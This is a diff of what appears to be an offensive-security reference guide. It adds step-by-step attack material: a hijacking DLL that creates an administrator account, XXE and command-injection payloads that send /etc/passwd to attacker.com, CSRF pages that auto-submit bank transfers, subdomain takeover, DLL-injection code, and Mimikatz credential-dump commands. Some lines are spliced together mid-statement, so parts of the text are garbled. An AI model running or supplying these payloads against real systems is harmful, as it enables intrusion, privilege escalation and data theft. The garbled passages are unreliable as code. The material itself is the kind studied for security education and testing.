@@ -1,4 +1,425 @@
-#### Sandbox Detection
+### DLL Hijacking - Complete Attack Process
+
+#### Understanding DLL Search Order
+```
+Windows searches for DLLs in this order:
+1. Directory of the application
+2. System directory (C:\Windows\System32)
+3. 16-bit system directory (C:\Windows\System)
+4. Windows directory (C:\Windows)
+5. Current directory
+6. PATH environment variable directories
+
+Attack: Place malicious DLL earlier in search order
+```
+
+#### Step-by-Step Exploitation
+```c
+// Step 1: Identify vulnerable application
+// Use Process Monitor to see DLL loads
+// Filter: Process Name is "target.exe" AND Result is "NAME NOT FOUND"
+// Found: target.exe tries to load missing.dll
+
+// Step 2: Create malicious DLL
+// malicious.c
+#include <windows.h>
+
+BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpReserved) {
+    switch(fdwReason) {
+        case DLL_PROCESS_ATTACH:
+            // Execute payload when DLL loads
+            system("cmd.exe /c net user hacker Password123! /add");
+            system("cmd.exe /c net localgroup administrators hacker /add");
+            break;
+    }
+    return TRUE;
+}
+
+// Export expected functions (if needed)
+__declspec(dllexport) void ExpectedFunction() {
+    // Dummy function to satisfy imports
+}
+
+// Step 3: Compile
+x86_64-w64-mingw32-gcc -shared -o missing.dll malicious.c
+
+// Step 4: Plant DLL
+// Place in application directory or writable PATH location
+copy missing.dll "C:\Program Files\VulnerableApp\"
+
+// Step 5: Wait for execution
+// When target.exe runs, our DLL loads first
+```
+
+### XXE (XML External Entity) - Full Exploitation Chain
+
+#### Step 1: Detect XXE
+```xml
+<!-- Test payload -->
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE test [
+  <!ENTITY xxe "test">
+]>
+<root>&xxe;</root>
+
+<!-- If "test" appears in response, DTD entities processed -->
+```
+
+#### Step 2: Read Local Files
+```xml
+<!-- Basic file read -->
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<root>&xxe;</root>
+
+<!-- Windows file read -->
+<!ENTITY xxe SYSTEM "file:///C:/Windows/win.ini">
+
+<!-- PHP file read (base64 to avoid parsing issues) -->
+<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/var/www/config.php">
+```
+
+#### Step 3: Blind XXE (Out-of-Band)
+```xml
+<!-- When no output reflected -->
+<!-- Host DTD on attacker server -->
+<!-- evil.dtd -->
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfiltrate SYSTEM 'http://attacker.com/?data=%file;'>">
+%eval;
+%exfiltrate;
+
+<!-- Injection payload -->
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % remote SYSTEM "http://attacker.com/evil.dtd">
+  %remote;
+]>
+<root></root>
+```
+
+#### Step 4: Advanced XXE Attacks
+```xml
+<!-- SSRF via XXE -->
+<!ENTITY xxe SYSTEM "http://internal-server:8080/admin">
+
+<!-- Port scanning -->
+<!ENTITY xxe SYSTEM "http://192.168.1.1:22">
+<!-- Timeout = port closed, Response = port open -->
+
+<!-- DOS via billion laughs -->
+<!DOCTYPE lolz [
+  <!ENTITY lol "lol">
+  <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+  <!-- Exponential expansion -->
+]>
+<lolz>&lol3;</lolz>
+```
+
+### Command Injection - Complete Methodology
+
+#### Step 1: Identify Injection Points
+```bash
+# Common vulnerable parameters
+?ip=127.0.0.1      # Ping functionality
+?file=report.pdf   # File operations
+?url=http://       # URL fetching
+?host=google.com   # DNS lookups
+```
+
+#### Step 2: Test for Injection
+```bash
+# Command separators
+; ls         # Unix command separator
+| whoami     # Pipe to new command
+|| id        # OR operator (runs if first fails)
+&& pwd       # AND operator (runs if first succeeds)
+& netstat    # Background process (Windows)
+\n/bin/ls    # Newline injection
+`id`         # Command substitution (backticks)
+$(whoami)    # Command substitution (modern)
+
+# Time-based detection (when no output)
+; sleep 10   # Unix/Linux
+| ping -c 10 127.0.0.1  # Unix/Linux
+& ping -n 10 127.0.0.1  # Windows
+```
+
+#### Step 3: Bypass Filters
+```python
+# Space filtering bypasses
+;ls${IFS}-la            # Internal Field Separator
+;ls<>-la               # Redirect operators
+;{ls,-la}              # Brace expansion
+;ls\x20-la             # Hex encoding
+
+# Blacklisted command bypasses
+# If 'cat' is blocked:
+ca\t /etc/passwd       # Tab character
+ca''t /etc/passwd      # Empty quotes
+ca""t /etc/passwd      # Empty double quotes
+c\at /etc/passwd       # Backslash escape
+/bin/c?t /etc/passwd   # Wildcard
+/bin/c* /etc/passwd    # Wildcard expansion
+
+# Encoding bypasses
+echo Y2F0IC9ldGMvcGFzc3dk | base64 -d | bash  # Base64
+```
+
+#### Step 4: Data Exfiltration
+```bash
+# DNS exfiltration
+cat /etc/passwd | xxd -p -c 16 | while read line; do ping -c 1 $line.attacker.com; done
+
+# HTTP exfiltration
+curl http://attacker.com/$(cat /etc/passwd | base64 | tr -d '\n')
+
+# Time-based extraction (blind)
+# Extract one character at a time
+if [ $(cat /etc/passwd | cut -c 1) == 'r' ]; then sleep 5; fi
+```
+
+### CSRF (Cross-Site Request Forgery) - Complete Attack
+
+#### Step 1: Identify State-Changing Actions
+```html
+<!-- Look for actions that modify data -->
+POST /transfer
+POST /change-password
+POST /delete-account
+GET /admin/deleteUser?id=123  <!-- Dangerous GET -->
+```
+
+#### Step 2: Analyze Request Requirements
+```http
+POST /transfer HTTP/1.1
+Host: bank.com
+Cookie: session=abc123
+Content-Type: application/x-www-form-urlencoded
+
+from=checking&to=savings&amount=1000
+
+Required:
+✓ Cookie (automatically sent by browser)
+✓ Known parameters (from, to, amount)
+✗ CSRF token (not present - vulnerable!)
+```
+
+#### Step 3: Create Attack Page
+```html
+<!-- Auto-submit form -->
+<html>
+<body onload="document.forms[0].submit()">
+  <form action="https://bank.com/transfer" method="POST">
+    <input type="hidden" name="from" value="victim_account">
+    <input type="hidden" name="to" value="attacker_account">
+    <input type="hidden" name="amount" value="10000">
+  </form>
+</body>
+</html>
+
+<!-- Using XMLHttpRequest (may fail due to CORS) -->
+<script>
+var xhr = new XMLHttpRequest();
+xhr.open("POST", "https://bank.com/transfer", true);
+xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+xhr.withCredentials = true;  // Include cookies
+xhr.send("from=victim&to=attacker&amount=10000");
+</script>
+
+<!-- Using fetch API -->
+<script>
+fetch('https://bank.com/transfer', {
+  method: 'POST',
+  credentials: 'include',  // Include cookies
+  headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+  body: 'from=victim&to=attacker&amount=10000'
+});
+</script>
+```
+
+#### Step 4: Bypass Defenses
+```javascript
+// Bypass referrer check
+// Use data: URI or about:blank as intermediary
+window.open('data:text/html,<script>window.location="http://target.com/action"</script>');
+
+// Bypass Content-Type restrictions
+// Change to allowed type if no proper validation
+fetch('https://target.com/api', {
+  method: 'POST',
+  credentials: 'include',
+  headers: {'Content-Type': 'text/plain'},  // Instead of application/json
+  body: '{"action":"delete"}'
+});
+
+// Method override
+// If only POST has CSRF protection
+<img src="https://target.com/delete?method=DELETE&id=123">
+```
+
+### Subdomain Takeover - Full Process
+
+#### Step 1: Enumerate Subdomains
+```bash
+# Find all subdomains
+subfinder -d target.com -o subdomains.txt
+amass enum -d target.com >> subdomains.txt
+cat subdomains.txt | sort -u > all_subdomains.txt
+
+# Check DNS records
+for sub in $(cat all_subdomains.txt); do
+  dig CNAME $sub +short
+done > cnames.txt
+```
+
+#### Step 2: Identify Vulnerable Services
+```python
+# Check for dangling DNS
+import dns.resolver
+import requests
+
+vulnerable_services = {
+    'amazonaws.com': 'AWS S3',
+    'azure-websites.net': 'Azure',
+    'cloudapp.net': 'Azure',
+    'github.io': 'GitHub Pages',
+    'heroku.com': 'Heroku',
+    'herokuapp.com': 'Heroku',
+    'shopify.com': 'Shopify'
+}
+
+def check_takeover(subdomain):
+    try:
+        # Get CNAME
+        answers = dns.resolver.resolve(subdomain, 'CNAME')
+        for rdata in answers:
+            cname = str(rdata.target)
+            
+            # Check if pointing to vulnerable service
+            for service, name in vulnerable_services.items():
+                if service in cname:
+                    print(f"[!] {subdomain} → {cname} ({name})")
+                    
+                    # Check if actually vulnerable
+                    try:
+                        r = requests.get(f"http://{subdomain}", timeout=5)
+                        if "404" in r.text or "Not Found" in r.text:
+                            print(f"[!!!] VULNERABLE: {subdomain}")
+                    except:
+                        print(f"[!!!] LIKELY VULNERABLE: {subdomain}")
+    except:
+        pass
+```
+
+#### Step 3: Claim Subdomain
+```bash
+# GitHub Pages
+1. Create repository named: vulnerable-subdomain.github.io
+2. Add CNAME file with: target.subdomain.com
+3. Configure Pages settings
+
+# AWS S3
+aws s3api create-bucket --bucket vulnerable-subdomain --region us-east-1
+echo "Takeover successful" > index.html
+aws s3 cp index.html s3://vulnerable-subdomain/
+
+# Heroku
+heroku create vulnerable-subdomain
+git push heroku master
+```
+
+### Process Injection - Advanced Techniques
+
+#### Classic DLL Injection (Step-by-Step)
+```c
+#include <windows.h>
+#include <stdio.h>
+
+int main(int argc, char* argv[]) {
+    DWORD pid = atoi(argv[1]);  // Target process ID
+    char* dllPath = argv[2];    // Path to malicious DLL
+    
+    // Step 1: Open target process
+    HANDLE hProcess = OpenProcess(
+        PROCESS_CREATE_THREAD | PROCESS_VM_OPERATION | 
+        PROCESS_VM_WRITE | PROCESS_VM_READ,
+        FALSE,
+        pid
+    );
+    
+    if (!hProcess) {
+        printf("Failed to open process\n");
+        return 1;
+    }
+    
+    // Step 2: Allocate memory in target
+    LPVOID remoteBuffer = VirtualAllocEx(
+        hProcess,
+        NULL,
+        strlen(dllPath) + 1,
+        MEM_COMMIT | MEM_RESERVE,
+        PAGE_READWRITE
+    );
+    
+    // Step 3: Write DLL path to target
+    WriteProcessMemory(
+        hProcess,
+        remoteBuffer,
+        dllPath,
+        strlen(dllPath) + 1,
+        NULL
+    );
+    
+    // Step 4: Get LoadLibrary address
+    LPVOID loadLibraryAddr = (LPVOID)GetProcAddress(
+        GetModuleHandle("kernel32.dll"),
+        "LoadLibraryA"
+    );
+    
+    // Step 5: Create remote thread to load DLL
+    HANDLE hThread = CreateRemoteThread(
+        hProcess,
+        NULL,
+        0,
+        (LPTHREAD_START_ROUTINE)loadLibraryAddr,
+        remoteBuffer,
+        0,
+        NULL
+    );
+    
+    printf("DLL injected successfully\n");
+    
+    // Cleanup
+    WaitForSingleObject(hThread, INFINITE);
+    CloseHandle(hThread);
+    CloseHandle(hProcess);
+    
+    return 0;
+}
+```
+
+#### Process Hollowing
+```c
+// Create legitimate process in suspended state
+STARTUPINFO si = {0};
+PROCESS_INFORMATION pi = {0};
+si.cb = sizeof(si);
+
+CreateProcess(
+    "C:\\Windows\\System32\\svchost.exe",  // Legitimate process
+    NULL,
+    NULL,
+    NULL,
+    FALSE,
+    CREATE_SUSPENDED,  // Don't start yet
+    NULL,
+    NULL,
+    &si,
+    &pi#### Sandbox Detection
 ```c
 // Check for common sandbox artifacts
 // Low RAM
@@ -847,7 +1268,119 @@ C:\Windows\repair\
 7. **Document**: Complete incident report
 8. **Improve**: Update defenses
 
-Remember: This guide is for educational and authorized testing purposes only. Always operate within legal boundaries and with proper authorization.
+## Important Contextual Explanations
+
+### Why These Topics Matter
+
+#### Understanding Attacker Motivation
+- **"The larger an enterprise gets, the more insecure it becomes"**: More systems = more attack surface, more employees = more social engineering targets, more complexity = more misconfigurations
+- **"You can be PCI compliant and be vulnerable as hell"**: Compliance is checkbox security - attackers don't care about your audit reports
+- **"There is no cloud, it's just someone else's computer"**: Your data is physically on someone else's hardware - trust but verify
+
+#### Real-World Attack Insights
+- **"Most sites aren't hacked via 0days"**: Attackers use known vulnerabilities because people don't patch - why burn a 0day when default passwords work?
+- **"Physical access is total access"**: If an attacker can touch your hardware, game over - they can boot from USB, pull hard drives, install keyloggers
+- **"Services can use ANY port"**: Don't assume port 80 is HTTP - attackers run SSH on 443 to bypass firewalls. Always verify, never assume.
+
+#### Testing Philosophy
+- **"If it is decided to sacrifice stealth for completeness during testing"**: Sometimes you need to be loud to find everything - automated scanners are obvious but thorough
+- **"Targeting niche vulns in each software"**: Generic scanners miss application-specific bugs - know your target's tech stack
+- **"Humanize the bug bounty process"**: Remember there's a human on both sides - be professional, clear, and helpful in reports
+
+#### Persistence & Detection
+- **"Removing obvious malware left to make you think you got rid of it"**: Attackers leave decoy malware - while you clean that, the real backdoor persists
+- **"6 month engagements allow for, like a real attacker, new exploits to be discovered"**: Real APTs persist for years - short pentests miss slow attacks
+- **"Red teamers impersonating APTs for detection"**: Practice against real techniques - your blue team needs to detect nation-state tactics
+
+#### Social Engineering Reality
+- **"SE through smoking"**: Smoking areas are goldmines - employees relax, badges visible, discussions happen, tailgating is easy
+- **"Users are the weakest link"**: All the firewalls in the world don't stop "Hey, can you plug this USB in for me?"
+- **"Cold reading"** techniques work because people want to believe - same psychology that makes psychics successful makes phishing work
+
+#### Development & Implementation
+- **"If you can't read it, don't use it"**: Public exploits often have backdoors - that Metasploit module might phone home to someone else
+- **"Check for hardcoded IPs and ports"**: Shellcode from exploitdb probably connects to the author's server - always modify before use
+- **"Size matters in buffer overflows"**: Every byte counts - shellcode must fit in available space, NOP sleds give margin for error
+
+#### Why Historical Knowledge Matters
+- **Kali evolution (SLAX→WHAX→BackTrack→Kali)**: Shows how tools evolved with the industry - what worked in BackTrack days might not now
+- **War dialing relevance**: Old techniques apply to new tech - war dialing became WiFi scanning, same concept different medium
+- **"Wesley Snipes IR port"**: Infrared was cutting-edge exfiltration - now we use Bluetooth/NFC, but principle remains
+
+#### Practical Testing Approach
+- **"Using unique systems and looking up handbooks"**: Default manuals are online - attacker reads the same manual you ignore
+- **"Monitoring daily differences of NMAP output"**: Services start at certain times - that backup server only appears at 3 AM
+- **"OS Detection can be manipulated"**: Admins fake banners to confuse attackers - don't trust, verify
+- **"Consider UDP ports too!"**: Everyone scans TCP - UDP services often forgotten and vulnerable
+
+#### Understanding Impact
+- **"Demonstrating impact"**: "I found SQL injection" vs "I downloaded your entire customer database" - show business impact
+- **"Risk is probability × dollar value"**: Help executives understand - not "critical vulnerability" but "$2M potential loss"
+- **"Primary, Secondary, Tertiary targets"**: Not all targets equal - Domain Controller matters more than print server
+
+#### Why Certain Attacks Work
+- **NBT-NS/LLMNR "outdated systems constantly calling out"**: Old protocols enabled by default - "Where's FILESERVER01?" broadcast to everyone
+- **"Better Responder"**: MultiRelay.py doesn't just capture hashes - relays them immediately for access
+- **"Time-based vulnerabilities"**: That backup script runs as root at midnight - time your exploit accordingly
+
+#### Defensive Considerations
+- **"Patches don't increase version but change vulnerability response"**: Same version, different patch level = different results
+- **"Firewall evasion through CRLF"**: Firewalls check headers - inject new headers, bypass rules
+- **"stateless HTTP session"**: HTTP doesn't remember you - that's why we have cookies and session tokens
+
+#### Advanced Persistent Threats
+- **"APTs persist for years"**: Not smash-and-grab - patient, methodical, goal-oriented
+- **"Living off the land"**: Why upload tools when Windows has PowerShell? Less detection, fewer artifacts
+- **"Assumed breach exercise"**: Start exercise post-compromise - tests detection and response, not prevention
+
+#### Development Security
+- **"Technical debt"**: That quick fix from 2 years ago is now a security hole - temporary solutions become permanent vulnerabilities
+- **"Shadow IT"**: That unofficial Dropbox account holds company secrets - users route around security for convenience
+- **"BYOD challenges"**: Personal device = personal apps = company data leakage
+
+#### Why Privacy Matters
+- **"Data brokers"**: Your information is for sale - attackers buy target profiles legally
+- **"Skip tracing techniques"**: Finding people who don't want to be found - same techniques for stalking or investigation
+- **"Facebook Marketplace hardware"**: Buying used computers = buying their data - hard drives tell stories
+
+#### Economic Factors
+- **"Others aren't likely to pay for functionality"**: Paid features less tested = more bugs
+- **"Database sales and underground marketplaces"**: Your breach becomes someone else's starting point
+- **"Bug bounty economics"**: Companies pay hackers because it's cheaper than breaches
+
+#### Methodological Insights
+- **"Tabletop exercises vs real incidents"**: Talking through scenarios is practice - real incidents are chaos
+- **"Purple team collaboration"**: Red and blue working together = faster improvement than adversarial
+- **"After action reviews"**: Every incident teaches - document failures and successes
+
+#### Historical Context Value
+- **"Chelsea Manning case study"**: Insider threats are real - privileged access + motivation = massive leaks
+- **"Stuxnet analysis"**: Nation-states will burn 0days for objectives - air gaps aren't perfect
+- **"Shadow Brokers impact"**: Government tools become criminal weapons - EternalBlue → WannaCry
+
+#### Tool Selection Reasoning
+- **"Why automated scanners are obvious"**: They test everything quickly = noisy - manual testing is stealthy but slow
+- **"Custom wordlists > generic"**: CeWL builds from target's website - their terminology > random words
+- **"Living documentation"**: Your notes from today save hours tomorrow - document everything
+
+### Key Philosophical Points
+
+#### Security Mindset
+- **"Think like an attacker to defend effectively"**: Defenders follow rules - attackers break them
+- **"Assume breach mentality"**: Not IF but WHEN - prepare for compromise, not just prevention
+- **"Defense in depth"**: Single controls fail - layer security like an onion
+
+#### Continuous Evolution
+- **"Stay updated on emerging threats"**: Yesterday's security is today's vulnerability
+- **"Never stop learning"**: Every day brings new techniques - complacency kills security
+- **"Practice ethical hacking within legal boundaries"**: Skills without ethics = criminal, ethics without skills = ineffective
+
+#### Reality Checks
+- **"Compliance ≠ Security"**: Passing audits doesn't stop hackers
+- **"Security through obscurity isn't security"**: Hidden doesn't mean secure
+- **"People are often the weakest link"**: Technical controls fail to human nature
+
+These contextual explanations show WHY each technique matters, not just WHAT it is - understanding motivation and impact makes better security professionals.
 
 ---
 
@@ -2310,37 +2843,54 @@ memStatus.dwLength = sizeof(memStatus# Complete Cybersecurity Reference Guide - 
 ## Pop Culture & Historical Context
 
 ### Classic Cybersecurity Films
-- **Johnny Mnemonic**: Data courier with cyberpunk themes - early vision of data smuggling
-- **GoldenEye**: Satellite weapon hacking - demonstrates infrastructure as weapon
-- **Disclosure**: Corporate espionage mixed with sexual harassment themes
-- **Jurassic Park**: "It's a Unix system!" - System security failures and backdoors (Nedry's white rabbit object)
-- **The Lawnmower Man**: Virtual reality and AI consciousness exploration
-- **Die Hard**: Building security systems and social engineering (fake security guard)
-- **Three Days of the Condor**: Intelligence operations, paranoia, and trust nobody
-- **Tron**: Early visualization of digital worlds and program security
-- **Pirates of Silicon Valley**: Tech industry origins and ethical considerations
+- **Johnny Mnemonic (1995)**: Data courier with brain storage - shows early vision of data smuggling and information overload
+- **GoldenEye (1995)**: Satellite weapon hacking - demonstrates how infrastructure becomes weaponized, EMP (Electromagnetic Pulse) attacks
+- **Disclosure (1994)**: Corporate espionage through email systems and database manipulation - shows insider threats
+- **Jurassic Park (1993)**: "It's a Unix system!" - Actually IRIX (SGI's Unix) FSN (File System Navigator) 3D file browser. Nedry's "white rabbit object" backdoor shows insider sabotage
+- **The Lawnmower Man (1992)**: Virtual reality and AI (Artificial Intelligence) consciousness - explores digital transcendence risks
+- **Die Hard (1988)**: Building security systems and social engineering - fake security guard, physical security bypass
+- **Three Days of the Condor (1975)**: Intelligence operations, "Trust nobody" principle - reading patterns reveal secrets
+- **Tron (1982)**: Early visualization of digital worlds - programs as entities, the MCP (Master Control Program) as malicious AI
+- **Pirates of Silicon Valley (1999)**: Tech industry origins - shows how Jobs and Gates started, ethical flexibility in business
 
 ### Essential Security Cinema
-- **Sneakers (1992)**: Social engineering masterpiece - "too many secrets" anagram
-- **WarGames (1983)**: War dialing, nuclear security, "Shall we play a game?"
-- **The Matrix (1999)**: Reality of security systems and control - red pill/blue pill
-- **Hackers (1995)**: "Hack the planet!" - Depicts hacker culture, though technically inaccurate
-- **The Net (1995)**: Identity theft and digital manipulation - pre-social media warning
+- **Sneakers (1992)**: Social engineering masterpiece - "too many secrets" anagram, "My voice is my passport"
+- **WarGames (1983)**: War dialing (automated phone scanning), WOPR (War Operation Plan Response) nuclear control, "Shall we play a game?"
+- **The Matrix (1999)**: Reality of security systems - red pill/blue pill choice, "there is no spoon" (question assumptions)
+- **Hackers (1995)**: "Hack the planet!" - Depicts hacker culture, though technically inaccurate. Shows dumpster diving, social engineering
+- **The Net (1995)**: Identity theft pre-social media - shows dangers of digital dependency, backdoors in software
 
 ### Modern Security Media
-- **Mr. Robot**: Realistic hacking techniques, mental health, and fsociety
-- **Black Mirror episodes**: Digital privacy implications and tech dystopia
-- **Silicon Valley**: Tech industry security culture, startup dynamics, and "middle-out compression"
+- **Mr. Robot**: Realistic hacking techniques - uses actual tools (Kali Linux, Metasploit), shows mental health aspects, fsociety (play on Anonymous)
+- **Black Mirror episodes**: Each explores different tech dystopia - "Shut Up and Dance" (webcam RAT - Remote Access Trojan), "Hated in the Nation" (IoT weaponization)
+- **Silicon Valley**: Tech industry security culture - "middle-out compression" (fictional but highlights tech hype), shows startup dynamics
 
 ### Historical Attacks & Actors
-- **NotPetya / Medoc phishing**: Supply chain attack disguised as ransomware
-- **Shadow Brokers**: NSA tool leak (EternalBlue/EternalRomance) - led to WannaCry
-- **MBR encryption**: Master boot record attacks for ransomware
-- **Lumma stealer**: Information stealing malware with 394,000+ infections
-- **Five Eyes Intelligence Alliance**: US, UK, Canada, Australia, New Zealand cooperation
-- **GRU (DUNE)**: Russian military intelligence operations and methodology
-- **Chelsea Manning**: WikiLeaks source - classified document disclosure
-- **How hacking groups get their names**: Often assigned by security researchers, not self-named
+- **NotPetya (2017)**: Disguised as ransomware, actually a wiper. Spread via MeDoc (Ukrainian tax software) supply chain attack. Cost $10+ billion globally
+- **Shadow Brokers (2016-2017)**: Leaked NSA (National Security Agency) tools including:
+  - EternalBlue: SMB (Server Message Block) exploit later used in WannaCry
+  - EternalRomance: Another SMB exploit
+  - DoublePulsar: Backdoor implant
+- **Stuxnet (2010)**: First known cyberweapon targeting physical infrastructure (Iranian nuclear centrifuges)
+- **Operation Aurora (2009)**: Chinese APT (Advanced Persistent Threat) targeting Google and others
+- **Lumma Stealer**: Information stealing malware with 394,000+ infections - steals passwords, cookies, crypto wallets
+
+### Intelligence Agencies & Groups
+- **Five Eyes Alliance**: Intelligence sharing between US, UK, Canada, Australia, New Zealand
+- **GRU (Main Intelligence Directorate)**: Russian military intelligence
+  - Unit 26165: APT28/Fancy Bear
+  - Unit 74455: Sandworm
+  - DUNE: Codename for GRU cyber operations
+- **APT Groups Naming**: Security companies assign names:
+  - FireEye: APT1, APT28, etc.
+  - CrowdStrike: Animal names (Bears=Russia, Pandas=China)
+  - Not self-designated names
+
+### Notable Figures & Cases
+- **Chelsea Manning**: Leaked 750,000+ classified documents to WikiLeaks - shows insider threat impact
+- **Edward Snowden**: NSA contractor who revealed mass surveillance programs (PRISM, XKeyscore)
+- **Kevin Mitnick**: Famous social engineer - "Ghost in the wires"
+- **How Hacking Groups Get Names**: Researchers assign based on tactics, targets, or artifacts found in malware
 
 ---
 
@@ -2348,51 +2898,115 @@ memStatus.dwLength = sizeof(memStatus# Complete Cybersecurity Reference Guide - 
 
 ### Core Security Principles
 
-#### CIA Triad
-- **Confidentiality**: Information accessible only to authorized parties
-- **Integrity**: Data accuracy and trustworthiness maintained
-- **Availability**: Systems accessible when needed
+#### CIA Triad (Confidentiality, Integrity, Availability)
+- **Confidentiality**: Information accessible only to authorized parties - encryption, access controls
+- **Integrity**: Data accuracy maintained - hashing, digital signatures
+- **Availability**: Systems accessible when needed - redundancy, DDoS (Distributed Denial of Service) protection
 
-#### AAA Framework
-- **Authentication**: Verify identity (who you are)
-- **Authorization**: Verify permissions (what you can do)
-- **Accounting**: Track actions (what you did)
+#### AAA Framework (Authentication, Authorization, Accounting)
+- **Authentication**: Verify identity - "Who are you?" (passwords, biometrics)
+- **Authorization**: Verify permissions - "What can you do?" (ACLs - Access Control Lists)
+- **Accounting**: Track actions - "What did you do?" (audit logs)
 
 #### Defense Strategies
-- **Defense in Depth**: Multiple security layers - like castle walls, moat, guards
-- **Zero Trust Architecture**: "Never trust, always verify" - assume breach
-- **Least Privilege**: Minimum access needed - janitor doesn't need CEO keys
+- **Defense in Depth**: Multiple security layers like castle defenses (walls, moat, guards)
+- **Zero Trust Architecture**: "Never trust, always verify" - assume breach has occurred
+- **Least Privilege**: Minimum access needed - janitor doesn't need CEO (Chief Executive Officer) keys
 - **Separation of Duties**: Split critical tasks - nuclear launch requires two keys
-- **Rules of Engagement**: Legal/ethical boundaries for testing - get written permission
+- **Rules of Engagement (RoE)**: Legal/ethical boundaries - always get written permission before testing
 
 ### Risk & Compliance Concepts
 
 #### Risk Calculation
-- **Formula**: Risk = Probability × Impact (Dollar Value)
-- **Example**: 10% chance of $100,000 breach = $10,000 risk value
+```
+Risk = Probability × Impact
+Example: 10% chance × $1,000,000 loss = $100,000 risk value
+```
 
-#### Time Metrics
-- **TTD (Time To Detect)**: How long to discover breach
+#### Important Time Metrics
+- **TTD (Time To Detect)**: How long to discover breach (industry average: 200+ days)
 - **TTM (Time To Mitigate)**: How long to fix after detection
-- **MTTD (Mean Time To Detection)**: Average detection time
-- **MTTR (Mean Time To Response)**: Average response time
+- **MTTD (Mean Time To Detection)**: Average detection time across incidents
+- **MTTR (Mean Time To Response/Repair)**: Average fix time
+- **MTBF (Mean Time Between Failures)**: Reliability metric
+- **RTO (Recovery Time Objective)**: Maximum acceptable downtime
+- **RPO (Recovery Point Objective)**: Maximum acceptable data loss
 
 #### ACID Properties (Database Integrity)
-- **Atomicity**: All or nothing transactions
-- **Consistency**: Valid state transitions only
-- **Isolation**: Concurrent operations don't interfere
-- **Durability**: Committed data persists
+- **Atomicity**: All-or-nothing transactions (debit AND credit, not just one)
+- **Consistency**: Database rules maintained (foreign keys valid)
+- **Isolation**: Concurrent transactions don't interfere
+- **Durability**: Committed data survives crashes
 
 ### Attack Surface & Vectors
 
-#### Single Point of Failure (SPOF)
-- Critical component whose failure brings down entire system
-- Examples: Single DNS server, lone database, one network link
+#### SPOF (Single Point of Failure)
+Components whose failure brings down everything:
+- Single ISP (Internet Service Provider) connection
+- One domain controller
+- Lone database server
+- Single network path
 
-#### Target Classification
-- **Primary targets**: Direct objective achievement (domain controller)
-- **Secondary targets**: Information gathering (HR systems for employee data)
-- **Tertiary targets**: Easy wins for distraction (outdated web server)
+#### Target Classification for Penetration Testing
+- **Primary targets**: Direct objective achievement (Domain Controller for AD - Active Directory compromise)
+- **Secondary targets**: Information gathering (HR systems for employee names/titles)
+- **Tertiary targets**: Easy wins for distraction (outdated web server to make noise while real attack happens elsewhere)
+
+#### Understanding Egress vs Ingress
+- **Ingress**: Incoming traffic (outside → inside) - usually heavily filtered
+- **Egress**: Outgoing traffic (inside → outside) - often overlooked, allows data exfiltration
+- Why it matters: "Attackers need ingress for access but egress for profit"
+
+---
+
+## Operating Systems Deep Dive
+
+### Windows Systems Architecture
+
+#### Core Windows Concepts
+- **ROOT/Administrator**: Highest Windows privilege (unlike Linux where root is UID 0)
+- **SYSTEM Account**: Higher than Administrator - services run as this
+- **Registry**: Hierarchical configuration database
+  - **HKLM (HKEY_LOCAL_MACHINE)**: System-wide settings
+  - **HKCU (HKEY_CURRENT_USER)**: User-specific settings
+  - **HKCR (HKEY_CLASSES_ROOT)**: File associations
+- **Event Viewer**: Centralized logging
+  - Security log: Authentication events (Event ID 4624 = successful logon)
+  - System log: Driver/service issues
+  - Application log: Program events
+- **UAC (User Account Control)**: Elevation prompt - can be bypassed via various methods
+- **Group Policy (GPO - Group Policy Object)**: Centralized configuration - "How enterprises shoot themselves in the foot at scale"
+
+#### Critical Windows Paths (Full Explanations)
+```
+C:\Windows\System32\Config\SAM     # Security Account Manager - contains password hashes
+C:\Windows\System32\Config\SYSTEM  # Contains SysKey to decrypt SAM
+C:\Windows\System32\Config\SOFTWARE # Installed software registry hive
+C:\Windows\System32\Config\SECURITY # Security policies
+C:\Windows\repair\SAM              # Backup SAM often forgotten, unencrypted
+%SYSTEMROOT%\repair\               # Old repair files may have plaintext passwords
+%TEMP% (C:\Users\[user]\AppData\Local\Temp) # Temporary files, often contains sensitive data
+%APPDATA% (C:\Users\[user]\AppData\Roaming) # Application data
+UserProfile\AppData\Local\Microsoft\Windows\Temporary Internet Files\ # Browser cache
+```
+
+#### Windows Authentication Deep Dive
+- **NTLM (NT LAN Manager) Hash**: 
+  - NTLMv1: Weak, deprecated but still found
+  - NTLMv2: Better but vulnerable to relay attacks
+  - Format: `Username:Domain:LMHash:NTHash`
+- **LSASS.exe (Local Security Authority Subsystem Service)**: 
+  - Process storing credentials in memory
+  - Target for Mimikatz dumps
+  - Protected Process Light (PPL) in newer Windows
+- **SAM Database**: Local user storage
+  - Locked while Windows running
+  - Volume Shadow Copy bypass
+  - Offline access via Linux
+- **Mimikatz**: The "Swiss Army knife" of Windows credentials
+  - `sekurlsa::logonpasswords` - Dump plaintext passwords
+  - `lsadump::sam` - Dump SAM hashes
+  - Works because Windows keeps passwords in memory for SSO (Single Sign-On)
 
 ---
 
@@ -2457,38 +3071,372 @@ wmic netlogin get name,lastlogon
 wmic desktop get screensaversecure,screensavertimeout
 ```
 
-#### Windows PowerShell
+#### Windows PowerShell & PowerShell ISE (Integrated Scripting Environment)
 ```powershell
 # Version and patches
+$PSVersionTable  # Shows PowerShell version - important for attack compatibility
 Get-Host | Select Version
-Get-HotFix
+Get-HotFix  # KB (Knowledge Base) patches installed - find missing patches
 
-# Security investigation
-Get-Acl C:\Windows
-Get-Process | Where-Object {$_.UserName -eq "SYSTEM"}
-Get-Service | Where-Object {$_.Status -eq "Running"}
-gwmi win32_useraccount            # Get user accounts
+# ISE - GUI for PowerShell development
+# Why attackers love PowerShell: Installed by default, powerful, trusted by AV
 
-# Execution methods
-IEX (IWR 'http://evil.com/script.ps1')  # Download & execute
-[System.Convert]::FromBase64String()     # Decode base64
+# Common attack patterns
